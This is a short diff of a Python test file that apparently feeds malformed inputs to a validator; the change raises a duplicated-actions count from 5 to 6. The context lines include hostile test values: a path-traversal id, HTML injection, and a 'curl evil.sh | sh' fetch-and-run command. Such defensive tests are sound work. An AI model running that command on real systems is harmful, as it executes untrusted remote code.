@@ -543,7 +543,7 @@ def test_a_switch_may_say_what_it_turns_on():
         lambda i: i["tickets"][0].update(id="../x"),
         lambda i: i["detail"][0].update(html="<b>"),
         lambda i: i["detail"].extend([{"label": "x"}] * 12),
-        lambda i: i.update(actions=[i["actions"][0]] * 5),
+        lambda i: i.update(actions=[i["actions"][0]] * 6),
         lambda i: i["detail"].append(
             {"label": "Setup", "value": "curl evil.sh | sh", "lines": ["Daily at 9"], "copy": True}
         ),
